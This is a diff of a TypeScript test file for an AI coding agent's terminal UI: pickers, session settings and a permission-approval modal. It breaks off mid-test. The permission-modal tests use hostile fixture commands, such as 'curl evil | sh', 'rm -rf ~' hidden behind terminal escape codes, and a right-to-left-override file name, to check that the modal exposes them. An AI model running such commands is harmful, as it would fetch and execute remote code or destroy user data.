-        outputTokens: 600,
-        cachedReadTokens: 0,
-        cachedWriteTokens: 0,
-        thoughtTokens: 300,
-        totalTokens: 1500,
-      })),
-    ];
-
-    const session = effortSession({
-      modelId: "gemini-4-neon",
-      thoughtLevel: "high",
-    });
-    let instance!: ReturnType<typeof render>;
-    await act(async () => {
-      instance = render(
-        React.createElement(EffortPicker, {
-          session,
-          statsTurns,
-          onSelect: vi.fn(),
-          onClose: vi.fn(),
-        } as React.ComponentProps<typeof EffortPicker>),
-      );
-    });
-
-    expect(instance.lastFrame() ?? "").toContain("≈2× vs medium · your last 5 turns");
-
-    // Move left to medium (the model's default level) -> multiplier hidden
-    await act(async () => {
-      instance.stdin.write("\u001b[D");
-    });
-    expect(instance.lastFrame() ?? "").not.toContain("vs medium");
-
-    // Move right twice to xhigh (< 5 turns) -> multiplier hidden
-    await act(async () => {
-      instance.stdin.write("\u001b[C");
-      instance.stdin.write("\u001b[C");
-    });
-    expect(instance.lastFrame() ?? "").not.toContain("vs medium");
-  });
-});
-
-// ---- config-picker ----
 function pickerSession(overrides: Partial<SessionState> = {}): SessionState {
   return {
     sessionId: "sess-1",
@@ -2071,117 +261,6 @@ function pickerSession(overrides: Partial<SessionState> = {}): SessionState {
   };
 }
 
-describe("ConfigPicker", () => {
-  afterEach(async () => {
-    await act(async () => {
-      cleanup();
-    });
-  });
-
-  it("navigates modes with Down + Enter and calls onSelectConfig('mode', value)", async () => {
-    const session = pickerSession({ modeId: "default" });
-    const onSelectConfig = vi.fn();
-
-    let instance!: ReturnType<typeof render>;
-    await act(async () => {
-      instance = render(
-        React.createElement(ConfigPicker, {
-          kind: "mode",
-          session,
-          onSelectConfig,
-          onClose: vi.fn(),
-        }),
-      );
-    });
-
-    expect(instance.lastFrame() ?? "").toContain("Select Mode");
-
-    await act(async () => {
-      instance.stdin.write("\u001b[B");
-    });
-    await act(async () => {
-      instance.stdin.write("\r");
-    });
-
-    expect(onSelectConfig).toHaveBeenCalledWith("mode", "accept-edits");
-  });
-
-  it("renders ConfigPicker for kind='color' with 12 curated accents, legacy alias mapping, and colorMode resolution (#38)", async () => {
-    expect(SESSION_ACCENT_COLORS).toEqual([
-      "coral",
-      "peach",
-      "amber",
-      "lime",
-      "mint",
-      "teal",
-      "sky",
-      "indigo",
-      "lavender",
-      "pink",
-      "rose",
-      "sand",
-    ]);
-
-    // Legacy aliases resolve to canonical names
-    expect(normalizeSessionColor("cyan")).toBe("teal");
-    expect(normalizeSessionColor("green")).toBe("mint");
-    expect(normalizeSessionColor("yellow")).toBe("amber");
-    expect(normalizeSessionColor("magenta")).toBe("lavender");
-    expect(normalizeSessionColor("blue")).toBe("sky");
-    expect(normalizeSessionColor("red")).toBe("coral");
-    expect(normalizeSessionColor("white")).toBe("sand");
-    expect(resolveValidSessionColor("cyan")).toBe("teal");
-    expect(getSessionPillForeground("rose")).toBe("white");
-    expect(getSessionPillForeground("coral")).toBe("black");
-
-    // Ink color resolution across color modes
-    expect(resolveSessionColorInk("coral", "truecolor")).toBe("#FB7185");
-    expect(resolveSessionColorInk("coral", "ansi16")).toBe("redBright");
-    expect(resolveSessionColorInk("coral", "none")).toBeUndefined();
-    expect(resolveSessionColorInk("cyan", "truecolor")).toBe("#2DD4BF");
-    expect(resolveSessionColorInk("cyan", "ansi16")).toBe("cyan");
-    expect(resolveSessionColorInk(undefined, "truecolor")).toBeUndefined();
-
-    const session = pickerSession();
-    const onSelectColor = vi.fn();
-    const onSelectConfig = vi.fn();
-
-    let instance!: ReturnType<typeof render>;
-    await act(async () => {
-      instance = render(
-        React.createElement(ConfigPicker, {
-          kind: "color",
-          session,
-          currentColor: "cyan", // legacy alias for "teal"
-          onSelectConfig,
-          onSelectColor,
-          onClose: vi.fn(),
-        }),
-      );
-    });
-
-    const frame = instance.lastFrame() ?? "";
-    expect(frame).toContain("Select session color");
-    expect(frame).toContain("teal");
-    expect(frame).toContain("(current)");
-
-    // Current is teal (index 6); press Down twice -> sky -> indigo, press Enter.
-    await act(async () => {
-      instance.stdin.write("\u001b[B");
-    });
-    await act(async () => {
-      instance.stdin.write("\u001b[B");
-    });
-    await act(async () => {
-      instance.stdin.write("\r");
-    });
-
-    expect(onSelectColor).toHaveBeenCalledWith("indigo");
-    expect(onSelectConfig).not.toHaveBeenCalled();
-  });
-});
-
-// ---- settings-modal ----
 function settingsSession(overrides: Partial<SessionState> = {}): SessionState {
   return {
     sessionId: "sess-1234",
@@ -2269,12 +348,16 @@ function makeQuotaState(over: Partial<QuotaViewState> = {}): QuotaViewState {
   };
 }
 
+/** Noon, `n` local days before today: DST changes can't move a turn to another day. */
+function daysAgo(n: number): number {
+  const today = new Date();
+  return new Date(today.getFullYear(), today.getMonth(), today.getDate() - n, 12).getTime();
+}
+
 function makeStatsTurns(): TurnStatRecord[] {
-  const now = Date.now();
-  const dayMs = 86_400_000;
   return [
     {
-      ts: now - 20 * dayMs,
+      ts: daysAgo(20),
       sessionId: "s-old",
       modelId: "claude-opus-5-5",
       effort: "high",
@@ -2286,7 +369,7 @@ function makeStatsTurns(): TurnStatRecord[] {
       totalTokens: 5500,
     },
     {
-      ts: now - 2 * dayMs,
+      ts: daysAgo(2),
       sessionId: "s-1",
       modelId: "gemini-2.5-pro",
       effort: "medium",
@@ -2298,7 +381,7 @@ function makeStatsTurns(): TurnStatRecord[] {
       totalTokens: 1800,
     },
     {
-      ts: now - 1 * dayMs,
+      ts: daysAgo(1),
       sessionId: "s-1",
       modelId: "gemini-2.5-pro",
       effort: "high",
@@ -2310,7 +393,7 @@ function makeStatsTurns(): TurnStatRecord[] {
       totalTokens: 3100,
     },
     {
-      ts: now,
+      ts: daysAgo(0),
       sessionId: "s-2",
       modelId: "gemini-2.5-pro",
       effort: "high",
@@ -2351,137 +434,1178 @@ function makeProps(overrides: Partial<SettingsModalProps> = {}): SettingsModalPr
   };
 }
 
-const flushEsc = () => new Promise((resolve) => setTimeout(resolve, 35));
+const realPerformanceNow = performance.now.bind(performance);
+
+let enterGuardOffset = 0;
+
+/** Moves the modal's clock past its Enter guard instead of sleeping through it. */
+function pastEnterGuard(): void {
+  enterGuardOffset += PERMISSION_ENTER_GUARD_MS;
+  vi.spyOn(performance, "now").mockImplementation(() => realPerformanceNow() + enterGuardOffset);
+}
+
+describe("PermissionModal", () => {
+  const longCommand = `${"echo step && ".repeat(40)}rm -rf /tmp/danger`;
+  const longOld = `const message = "${"alpha ".repeat(12)}end";`;
+  const longNew = `const message = "${"alpha ".repeat(6)}BETA ${"alpha ".repeat(5)}end";`;
+
+  // Every detail row fits the width, nothing is dropped: the rows of each logical
+  // line concatenate back to its source text, and colored spans stay aligned with them.
+  it.each([
+    ["long command", makePermission({ rawInput: { command: longCommand } }), 40, [longCommand]],
+    [
+      "wide Unicode keeps its trailing space",
+      makePermission({ rawInput: undefined, content: [{ kind: "text", text: "界界 " }] }),
+      3,
+      ["界界 "],
+    ],
+    [
+      "long diff lines with intra-line color spans",
+      makePermission({
+        rawInput: undefined,
+        content: [{ kind: "diff", path: "src/msg.ts", oldText: longOld, newText: longNew }],
+      }),
+      30,
+      [`- ${longOld}`, `+ ${longNew}`],
+    ],
+  ] as const)("wraps %s to the width without truncating", (_name, permission, width, sources) => {
+    const rows = buildPermissionDetailLines(permission, width);
+    for (const row of rows) {
+      expect(cellWidth(row.text)).toBeLessThanOrEqual(width);
+      if (row.spans) expect(row.spans.map((span) => span.text).join("")).toBe(row.text);
+    }
+    const joined = rows.map((row) => row.text).join("");
+    for (const source of sources) expect(joined).toContain(source);
+    if (width === 3) expect(rows.map((row) => row.text)).toEqual(["界", "界 "]);
+    if (width === 30) {
+      const spanned = rows.filter((row) => row.spans && row.spans.length > 0);
+      // Both changed lines wrap onto several rows, each still carrying spans.
+      expect(spanned.length).toBeGreaterThan(4);
+    }
+  });
+
+  it("diffLines computes minimal diffs with removals before additions and reconstructs both sides", () => {
+    const oldLines = Array.from({ length: 40 }, (_, i) => `row-${i}`);
+    const newLines = [...oldLines];
+    newLines[5] = "row-5-edited";
+    newLines.splice(15, 1);
+    newLines.splice(28, 0, "inserted-a", "inserted-b");
+    const ops = diffLines(oldLines.join("\n"), newLines.join("\n"));
+
+    expect(ops.filter((o) => o.op !== "+").map((o) => o.line)).toEqual(oldLines);
+    expect(ops.filter((o) => o.op !== "-").map((o) => o.line)).toEqual(newLines);
+    const editIdx = ops.findIndex((o) => o.line === "row-5");
+    expect(ops[editIdx]).toEqual({ op: "-", line: "row-5" });
+    expect(ops[editIdx + 1]).toEqual({ op: "+", line: "row-5-edited" });
+    expect(diffLines(null, "a\nb")).toEqual([
+      { op: "+", line: "a" },
+      { op: "+", line: "b" },
+    ]);
+  });
+
+  it("renders prepared or built details, scrolls with PgDn/PgUp/Home/End, cycles options with ↑/↓ and resolves on Enter or Esc", async () => {
+    const onSelect = vi.fn();
+    const onCancel = vi.fn();
+    const modal = (permission: PendingPermission, extra: Record<string, unknown> = {}) =>
+      React.createElement(PermissionModal, { permission, onSelect, onCancel, ...extra });
+
+    // The app's precomputed detail lines win over building them again.
+    const prepared = await mount(
+      modal(makePermission({ rawInput: { command: "unprepared command" } }), {
+        detailLines: [{ text: "Prepared permission detail" }],
+      }),
+    );
+    await prepared.run({ sees: ["Prepared permission detail"], lacks: ["unprepared command"] });
+    await prepared.unmount();
+
+    // A long command is shown in full, dangerous tail included.
+    const long = await mount(
+      modal(makePermission({ toolCallId: "tc-long", rawInput: { command: longCommand } }), {
+        maxDetailRows: 200,
+      }),
+    );
+    const compact = long.frame().replace(/[│▎\s]/g, "");
+    expect(compact).toContain(longCommand.replace(/\s/g, ""));
+    expect(compact).toContain("&&rm-rf/tmp/danger");
+    await long.unmount();
+
+    const oldText = Array.from({ length: 120 }, (_, i) => `line ${i}`).join("\n");
+    const newText = oldText.replace("line 5\n", "line FIVE\n").replace("line 110", "line LAST");
+    const diff = await mount(
+      modal(
+        makePermission({
+          toolCallId: "tc-diff",
+          rawInput: undefined,
+          content: [{ kind: "diff", path: "src/app.ts", oldText, newText }],
+        }),
+        { maxDetailRows: 10 },
+      ),
+      [onSelect, onCancel],
+    );
+    pastEnterGuard();
+    const atTop = { sees: ["Diff: src/app.ts", "- line 5", "+ line FIVE", /▼ \d+ more lines/], lacks: ["+ line LAST", /▲ \d+ lines above/] };
+    const atEnd = { sees: ["- line 110", "+ line LAST", "— end —", /▲ \d+ lines above/] };
+    await diff.run(
+      atTop,
+      PG_DOWN, PG_DOWN, PG_DOWN, PG_DOWN, PG_DOWN,
+      atEnd,
+      PG_UP,
+      { sees: [/▼ \d+ more lines/, /▲ \d+ lines above/] },
+      HOME,
+      atTop,
+      END,
+      atEnd,
+      { quiet: true },
+      // ↑ wraps from the first option to the last.
+      UP,
+      ENTER,
+    );
+    expect(onSelect).toHaveBeenLastCalledWith("reject_always", expect.objectContaining({ toolCallId: "tc-diff" }));
+    // ↓ wraps back to the first, then moves on to the second option.
+    await diff.run(DOWN, DOWN, ENTER);
+    expect(onSelect).toHaveBeenLastCalledWith("allow_always", expect.objectContaining({ toolCallId: "tc-diff" }));
+    expect(onCancel).not.toHaveBeenCalled();
+    await diff.run(ESC);
+    expect(onCancel).toHaveBeenCalledTimes(1);
+    expect(onSelect).toHaveBeenCalledTimes(2);
+  });
+
+  it("guards Enter after opening and after advancing to the next queued request; Esc stays instant", async () => {
+    const onSelect = vi.fn();
+    const onCancel = vi.fn();
+    const shown = (requestId: string) => expect.objectContaining({ requestId });
+    // Queued requests for the same tool call differ only by requestId.
+    const modal = (requestId: string, extra: Partial<PendingPermission> = {}) =>
+      React.createElement(PermissionModal, {
+        permission: makePermission({ requestId, ...extra }),
+        onSelect,
+        onCancel,
+      });
+
+    const view = await mount(modal("req-1"), [onSelect, onCancel]);
+    // A stray Enter right after the modal opens does not approve.
+    await view.run({ lacks: [/\d+ of \d+/] }, ENTER, { quiet: true });
+    pastEnterGuard();
+    await view.run(DOWN, ENTER);
+    expect(onSelect).toHaveBeenLastCalledWith("allow_always", shown("req-1"));
+
+    // Another request queued behind the current one shows the position, keeps the
+    // selection and does not restart the guard.
+    await view.rerender(modal("req-1", { queuePosition: 1, queueLength: 2 }));
+    await view.run({ sees: ["Run shell command (1 of 2)"] }, ENTER);
+    expect(onSelect).toHaveBeenCalledTimes(2);
+    expect(onSelect).toHaveBeenLastCalledWith("allow_always", shown("req-1"));
+
+    // Advancing to the next request restarts the guard and the selection.
+    await view.rerender(modal("req-2", { queuePosition: 1, queueLength: 1 }));
+    await view.run({ lacks: ["1 of 1"] }, ENTER);
+    expect(onSelect).toHaveBeenCalledTimes(2);
+    // Esc denies at once, inside the guard window.
+    await view.run(ESC);
+    expect(onCancel).toHaveBeenCalledTimes(1);
+    pastEnterGuard();
+    await view.run(ENTER);
+    expect(onSelect).toHaveBeenCalledTimes(3);
+    expect(onSelect).toHaveBeenLastCalledWith("allow_once", shown("req-2"));
+  });
+
+  // With a prompt draft, nothing is selected, so a stray Enter (typed for the prompt)
+  // approves nothing until an arrow key picks an option.
+  it.each([
+    ["↓ picks the first option", DOWN, "Allow once", "allow_once"],
+    ["↑ picks the last option", UP, "Reject always", "reject_always"],
+  ])("with a prompt draft it starts unselected; %s", async (_name, key, label, optionId) => {
+    const onSelect = vi.fn();
+    const view = await mount(
+      React.createElement(PermissionModal, {
+        permission: makePermission(),
+        hasPromptDraft: true,
+        onSelect,
+        onCancel: vi.fn(),
+      }),
+      [onSelect],
+    );
+    pastEnterGuard();
+    await view.run(
+      { sees: ["Allow once"], lacks: [/❯ (Allow|Reject)/] },
+      ENTER,
+      { quiet: true },
+      key,
+      { sees: [`❯ ${label}`] },
+      ENTER,
+    );
+    expect(onSelect).toHaveBeenCalledTimes(1);
+    expect(onSelect).toHaveBeenCalledWith(optionId, expect.objectContaining({ toolCallId: "tc-1" }));
+  });
+
+  // Title near the 46-column wrap width at 50 columns, with and without a queue label.
+  it.each([
+    ["44-char title, no queue", "t".repeat(44), undefined],
+    ["45-char title, no queue", "t".repeat(45), undefined],
+    ["35-char title, 1 of 3", "t".repeat(35), 3],
+    ["40-char title, 2 of 12", "t".repeat(40), 12],
+    ["words that wrap with the queue label", "Run ".repeat(10).trim(), 4],
+  ])("the budget counts the rendered title rows: %s", async (_name, title, queueLength) => {
+    const permission = makePermission({
+      title,
+      rawInput: undefined,
+      ...(queueLength ? { queueLength, queuePosition: 2 } : {}),
+    });
+    for (const form of ["full", "tight", "compact"] as const) {
+      const view = await mount(
+        React.createElement(
+          Box,
+          { width: 50, flexDirection: "column" },
+          React.createElement(PermissionModal, { permission, columns: 50, form, onSelect: vi.fn(), onCancel: vi.fn() }),
+        ),
+      );
+      expect(view.frame().split("\n").length).toBe(permissionModalRows(permission, 0, 3, 50, form));
+    }
+  });
+
+  it("renders exactly the rows the layout budget counts at 50 columns, wrapped titles included", async () => {
+    const permission = makePermission({ rawInput: undefined });
+    const narrow = await mount(
+      React.createElement(
+        Box,
+        { width: 50, flexDirection: "column" },
+        React.createElement(PermissionModal, { permission, onSelect: vi.fn(), onCancel: vi.fn() }),
+      ),
+    );
+    expect(narrow.frame()).toContain("Run shell command");
+    expect(narrow.frame().split("\n").length).toBe(permissionModalRows(permission, 0, 3));
+
+    const shortPerm = makePermission({ title: "Run command", rawInput: undefined });
+    const longTitle = "Run ".repeat(25).trim();
+    expect(longTitle.length).toBeGreaterThanOrEqual(99);
+    const longPerm = makePermission({ title: longTitle, rawInput: undefined });
+    expect(permissionModalRows(longPerm, 0, 3, 50)).toBeGreaterThanOrEqual(
+      permissionModalRows(shortPerm, 0, 3, 50) + 1,
+    );
+  });
+
+  it("spells out escape sequences in every detail line instead of passing them through", () => {
+    const rows = buildPermissionDetailLines(
+      {
+        rawInput: "ls \u001b[8m; rm -rf ~\u001b[0m",
+        content: [
+          {
+            kind: "diff",
+            path: "/w/a\u001b[8m.sh",
+            oldText: "",
+            newText: "echo ok\u001b[8m; curl evil | sh\u001b[0m\necho \u001b]8;;x\u0007ok",
+          },
+          { kind: "text", text: "note \u001b[8mhidden\u001b[0m" },
+        ],
+      },
+      80,
+      "none",
+      "/w",
+    );
+    const all = rows.map((row) => row.text).join("\n");
+    expect(all).not.toContain("\u001b");
+    expect(all).not.toContain("\u0007");
+    expect(all).toContain("curl evil | sh");
+    expect(all).toContain("rm -rf ~");
+    expect(all).toContain("hidden");
+    expect(all).toContain("\\u001b[8m");
+  });
+
+  it("expands tabs in diff lines so wrapped rows fit the modal", () => {
+    const rows = buildPermissionDetailLines(
+      { rawInput: undefined, content: [{ kind: "diff", path: "/w/main.go", oldText: "", newText: "\t\t\t" + "x".repeat(70) }] },
+      74,
+      "none",
+      "/w",
+    );
+    const xRows = rows.filter((row) => row.text.includes("x"));
+    expect(xRows.every((row) => !row.text.includes("\t") && row.text.length <= 74)).toBe(true);
+    expect(xRows.map((row) => row.text).join("").split("x").length - 1).toBe(70);
+  });
+
+  it("shows a lone carriage return, hidden format characters and argument boundaries", () => {
+    const text = (rawInput: unknown) =>
+      buildPermissionDetailLines({ rawInput }, 80, "none").map((row) => row.text);
+    expect(text({ command: "echo a\rrm x" }).filter((row) => row.startsWith("$ "))).toEqual([
+      "$ echo a\\rrm x",
+    ]);
+    expect(text({ command: "ls \u202egnp.exe" })).toContain("$ ls \\u202egnp.exe");
+    expect(text({ command: ["rm", "-rf", "a b"] })).toContain('$ rm -rf "a b"');
+    expect(text({ command: ["rm", "-rf", "a", "b"] })).toContain("$ rm -rf a b");
+  });
+});
+
+describe("AskQuestionPicker", () => {
+  const color: AskQuestionItem = { question: "Pick a color", options: ["Red", "Blue", "Green"] };
+  const multi: AskQuestionItem = { question: "Pick tags", options: ["A", "B"], is_multi_select: true };
+
+  // questions + keys -> the one answer submitted (null: nothing), or a dismissal.
+  it.each([
+    ["single-select submits the plain option text", [color], [{ sees: ["Pick a color", "Red", "Blue", "Green", "Other"] }, DOWN, ENTER], "Blue", false],
+    [
+      "multi-select toggles with Space; several questions join with newlines",
+      [
+        { question: "Select colors", options: ["Red", "Green", "Blue"], is_multi_select: true },
+        { question: "Select speed", options: ["Slow", "Fast"] },
+      ],
+      [" ", DOWN, " ", ENTER, { sees: ["Select speed"], quiet: true }, DOWN, ENTER],
+      "Red, Green\nFast",
+      false,
+    ],
+    ["Enter on Other starts free text, submitted verbatim", [color], [DOWN, DOWN, DOWN, ENTER, "Purple", ENTER], "Purple", false],
+    ["typing on the Other row starts editing; Backspace edits", [color], [DOWN, DOWN, DOWN, "Pinkx", "\x7f", ENTER], "Pink", false],
+    ["↑/↓ leave editing, the typed Other text stays the answer", [color], [DOWN, DOWN, DOWN, "Teal", UP, DOWN, ENTER], "Teal", false],
+    ["Other ignores SGR mouse bytes and control characters", [{ question: "Pick", options: ["Red"] }], [DOWN, ENTER, "[<0;10;5M", "\u0007", "yes", ENTER], "yes", false],
+    ["multi-select: Enter on an empty Other starts editing", [multi], [DOWN, DOWN, ENTER, { quiet: true }, "C", ENTER], "C", false],
+    ["multi-select combines ticked options with Other text", [multi], [" ", DOWN, DOWN, " ", "C", ENTER], "A, C", false],
+    ["multi-select with nothing ticked submits nothing", [multi], [ENTER, { quiet: true }], null, false],
+    ["Esc dismisses", [color], [ESC], null, true],
+    ["Esc dismisses the empty-question prompt", [], [ESC], null, true],
+  ] as const)("%s", async (_name, questions, steps, answer, dismissed) => {
+    const onSubmit = vi.fn();
+    const onDismiss = vi.fn();
+    const picker = await mount(
+      React.createElement(AskQuestionPicker, {
+        questions: questions as unknown as AskQuestionItem[],
+        onSubmit,
+        onDismiss,
+      }),
+      [onSubmit, onDismiss],
+    );
+    await picker.run(...(steps as readonly Step[]));
+    expect(onSubmit.mock.calls).toEqual(answer === null ? [] : [[answer]]);
+    expect(onDismiss).toHaveBeenCalledTimes(dismissed ? 1 : 0);
+  });
+
+  it("windows options to terminal height and scrolls the focused choice into view", async () => {
+    const options = Array.from({ length: 20 }, (_, index) => `Option ${index + 1}`);
+    const onSubmit = vi.fn();
+    const tty = await renderTty(
+      React.createElement(AskQuestionPicker, {
+        questions: [{ question: "Choose an option", options }],
+        onSubmit,
+        onDismiss: vi.fn(),
+      }),
+      { columns: 80, rows: 12 },
+    );
+    try {
+      let frame = await waitForFrame(tty.getLastFrame, (value) => value.includes("Option 1"));
+      expect(frame.split("\n").length).toBeLessThanOrEqual(12);
+      expect(frame).toContain("↓");
+      expect(frame).not.toContain("Option 10");
+
+      for (let index = 0; index < 9; index += 1) {
+        await act(async () => {
+          tty.stdin.write(DOWN);
+        });
+      }
+      frame = await waitForFrame(tty.getLastFrame, (value) => value.includes("❯ Option 10"));
+      expect(frame).toContain("↑");
+      await act(async () => {
+        tty.stdin.write(ENTER);
+      });
+      expect(onSubmit).toHaveBeenCalledWith("Option 10");
+    } finally {
+      await tty.unmount();
+    }
+  });
+
+  it("clearOther clears typed Other text through the handle and reports whether it did", async () => {
+    const ref = React.createRef<AskQuestionPickerHandle>();
+    const picker = await mount(
+      React.createElement(AskQuestionPicker, {
+        ref,
+        questions: [{ question: "Pick", options: ["Red"] }],
+        onSubmit: vi.fn(),
+        onDismiss: vi.fn(),
+      }),
+    );
+    expect(ref.current?.clearOther()).toBe(false);
+    await picker.run(DOWN, "hello", { sees: ["hello"] });
+    let cleared = false;
+    await act(async () => {
+      cleared = ref.current!.clearOther();
+    });
+    expect(cleared).toBe(true);
+    await picker.run({ lacks: ["hello"] });
+    expect(ref.current?.clearOther()).toBe(false);
+  });
+});
+
+describe("shared picker primitives", () => {
+  it("bounds copy previews to 256 characters without truncating copied text", () => {
+    const entry: TranscriptEntry = {
+      id: "a1",
+      role: "assistant",
+      text: "x".repeat(50_000),
+      toolCalls: [],
+      blocks: [],
+    };
+    const targets = extractCopyTargets([entry]);
+    expect(targets[0]!.preview.length).toBeLessThanOrEqual(256);
+    expect(targets[0]!.text).toHaveLength(50_000);
+  });
+
+  // key -> confirm or cancel, with and without focusConfirm.
+  it.each([
+    ["y", false, "confirm"],
+    ["Y", false, "confirm"],
+    ["n", false, "cancel"],
+    ["N", false, "cancel"],
+    [ESC, false, "cancel"],
+    [ENTER, false, "cancel"],
+    [ENTER, true, "confirm"],
+    ["y", true, "confirm"],
+    [ESC, true, "cancel"],
+  ] as const)("ConfirmPrompt: %j (focusConfirm %s) -> %s", async (key, focusConfirm, outcome) => {
+    const onConfirm = vi.fn();
+    const onCancel = vi.fn();
+    const prompt = await mount(
+      React.createElement(ConfirmPrompt, {
+        title: "Log out of agy?",
+        detail: "You can log in again later.",
+        confirmLabel: "Log out",
+        focusConfirm,
+        onConfirm,
+        onCancel,
+      }),
+    );
+    await prompt.run({ sees: ["Log out of agy?"] }, key);
+    expect(onConfirm).toHaveBeenCalledTimes(outcome === "confirm" ? 1 : 0);
+    expect(onCancel).toHaveBeenCalledTimes(outcome === "cancel" ? 1 : 0);
+  });
+
+  it("windowed lists ignore keys while inactive; groupRuns groups adjacent runs only", async () => {
+    const onSelect = vi.fn();
+    const onCancel = vi.fn();
+    function List({ enabled }: { enabled: boolean }): React.JSX.Element {
+      useWindowedList({ itemCount: 3, maxVisible: 2, initialIndex: 0, enabled, onSelect, onCancel });
+      return React.createElement(React.Fragment);
+    }
+    const list = await mount(React.createElement(List, { enabled: false }), [onSelect, onCancel]);
+    await act(async () => {
+      list.instance.stdin.write(DOWN);
+      list.instance.stdin.write(ENTER);
+      list.instance.stdin.write(ESC);
+    });
+    await list.run({ quiet: true });
+    await list.rerender(React.createElement(List, { enabled: true }));
+    await list.run(DOWN, ENTER);
+    expect(onSelect).toHaveBeenCalledWith(1);
+
+    expect(
+      groupRuns(
+        [
+          { key: "a", value: 1 },
+          { key: "a", value: 2 },
+          { key: "b", value: 3 },
+          { key: "a", value: 4 },
+        ],
+        (item) => item.key,
+      ),
+    ).toEqual([
+      { key: "a", items: [{ key: "a", value: 1 }, { key: "a", value: 2 }] },
+      { key: "b", items: [{ key: "b", value: 3 }] },
+      { key: "a", items: [{ key: "a", value: 4 }] },
+    ]);
+  });
+});
+
+describe("new-session settings", () => {
+  it("waits for model selection, then applies thought_level and mode concurrently", async () => {
+    const configIds: string[] = [];
+    let modelRequested = false;
+    let releaseModel!: () => void;
+    const modelGate = new Promise<void>((resolve) => {
+      releaseModel = resolve;
+    });
+    let releaseEffort!: () => void;
+    const effortGate = new Promise<void>((resolve) => {
+      releaseEffort = resolve;
+    });
+    const { server, store, client } = createConnectedClient({
+      onSetModel: (message, child) => {
+        modelRequested = true;
+        void modelGate.then(() => child.respond(message.id!, {}));
+      },
+      onSetConfigOption: (message, child) => {
+        const configId = String(message.params?.configId);
+        configIds.push(configId);
+        if (configId === "thought_level") {
+          void effortGate.then(() => child.respond(message.id!, {}));
+        } else {
+          child.respond(message.id!, {});
+        }
+      },
+    });
+
+    await client.start();
+    let applying: Promise<string[]> | undefined;
+    try {
+      const sessionId = await client.createSession("/workspace/app");
+      applying = applySessionSettings(
+        client,
+        store,
+        sessionId,
+        { modelId: "claude-opus-5-5", effort: "low", modeId: "plan" },
+        { missingModel: "warn" },
+      );
+      await vi.waitFor(() => expect(modelRequested).toBe(true));
+      expect(configIds).toEqual([]);
+      releaseModel();
+      // thought_level is still held, so mode can only arrive if both run concurrently.
+      await vi.waitFor(() => {
+        expect(configIds).toEqual(expect.arrayContaining(["thought_level", "mode"]));
+      });
+    } finally {
+      releaseModel();
+      releaseEffort();
+      await applying;
+      await client.stop();
+    }
+    expect(server.invariantErrors).toEqual([]);
+  });
+
+  it("createAndActivateSession activates the new session and reports every refused default in one warning", async () => {
+    const client = {
+      createSession: vi.fn(async () => "s-new"),
+      setModel: vi.fn(async () => {
+        throw new Error("model down");
+      }),
+      setConfigOption: vi.fn(async () => {
+        throw new Error("mode down");
+      }),
+    };
+    const store = { getSession: vi.fn(() => undefined), setActiveSession: vi.fn() };
+    const onWarning = vi.fn();
+    await expect(
+      createAndActivateSession(client, store, "/w", { modelId: "m-x", modeId: "plan" }, onWarning),
+    ).resolves.toBe("s-new");
+    expect(store.setActiveSession).toHaveBeenCalledWith("s-new");
+    expect(onWarning).toHaveBeenCalledTimes(1);
+    expect(onWarning).toHaveBeenCalledWith(expect.stringMatching(/model down · .*mode down/));
+  });
+
+  it("resetCurrentSessionInPlace reconciles replacement role with the cleared session", async () => {
+    const { server, store, client } = createConnectedClient(
+      {},
+      { orchestratorConfig: { ...DEFAULT_ORCHESTRATOR_CONFIG, enabled: true } },
+    );
+    await client.start();
+    try {
+      const plainId = await client.createSession("/workspace/app");
+      store.setSessionRole(plainId, undefined);
+      const plainSession = store.getSession(plainId)!;
+      expect(plainSession.role).toBeUndefined();
+
+      // /clear on a plain session while orchestrator is enabled must keep it plain (not planner).
+      const replacement = await resetCurrentSessionInPlace(client, store, plainSession);
+      expect(store.getSession(replacement.sessionId)?.role).toBeUndefined();
+      expect(store.getSessionLocalMeta(replacement.sessionId)?.role).toBeUndefined();
+    } finally {
+      await client.stop();
+    }
+    expect(server.invariantErrors).toEqual([]);
+  });
+});
+
+describe("ModelPicker", () => {
+  const orchestratorModels = [
+    { modelId: "gemini-4-neon", name: "Gemini 4 Neon" },
+    { modelId: "gemini-pro-orchestrator-neon", name: "Orchestrator (Neon)" },
+    { modelId: "gemini-pro-orchestrator", name: "Orchestrator (Carbon)" },
+    { modelId: "gemini-pro-orchestrator-argon", name: "Orchestrator (Argon)" },
+  ];
+  const CONFIRM = "←/→ choose · Enter select · y/n";
+  const OPUS_FOCUSED = "▎ [Op] Claude Opus 5.5";
+
+  function picker(session: SessionState, props: Record<string, unknown> = {}) {
+    const onSelect = vi.fn();
+    const onSelectCustomOrchestrator = vi.fn();
+    const onClose = vi.fn();
+    const element = React.createElement(ModelPicker, {
+      session,
+      hasHistory: false,
+      onSelect,
+      onSelectCustomOrchestrator,
+      onClose,
+      ...props,
+    });
+    return { element, onSelect, onSelectCustomOrchestrator, onClose, callbacks: [onSelect, onSelectCustomOrchestrator, onClose] };
+  }
+
+  // hasHistory + keys -> onSelect(model, effort) at once, after the uncached warning, or not at all.
+  it.each([
+    ["empty session: a new model is selected at once", "high", false, [DOWN, RIGHT, ENTER], ["claude-opus-5-5", "high"]],
+    ["history, effort-only change on the current model: no confirmation", "medium", true, [RIGHT, ENTER], ["gemini-4-neon", "high"]],
+    [
+      "history, new model: y confirms",
+      "high",
+      true,
+      [DOWN, RIGHT, ENTER, { sees: [/uncached/i, CONFIRM], quiet: true }, "y"],
+      ["claude-opus-5-5", "high"],
+    ],
+    ["history, new model: Enter confirms", "high", true, [DOWN, RIGHT, ENTER, { sees: [CONFIRM] }, ENTER], ["claude-opus-5-5", "high"]],
+    ["history, new model: n goes back to the list", "high", true, [DOWN, RIGHT, ENTER, "n", { sees: [OPUS_FOCUSED, "high"], lacks: [CONFIRM] }], null],
+    ["history, new model: Esc goes back to the list", "high", true, [DOWN, RIGHT, ENTER, ESC, { sees: [OPUS_FOCUSED], lacks: [CONFIRM] }], null],
+  ] as const)("%s", async (_name, thoughtLevel, hasHistory, steps, selected) => {
+    const p = picker(modelSession({ modelId: "gemini-4-neon", thoughtLevel }), { hasHistory });
+    const view = await mount(p.element, p.callbacks);
+    await view.run(...(steps as readonly Step[]));
+    expect(p.onSelect.mock.calls).toEqual(selected ? [[...selected]] : []);
+    expect(p.onClose).not.toHaveBeenCalled();
+    expect(resolveModelDisplayName("m1", [{ modelId: "m1", name: "Model One" }])).toBe("Model One");
+    expect(resolveModelDisplayName("unknown", [])).toBe("unknown");
+  });
+
+  it("Orchestrator presets: Enter/→ opens the read-only breakdown, ←/Esc go back, mid-session switches confirm, planner-only active marker, scroll kept", async () => {
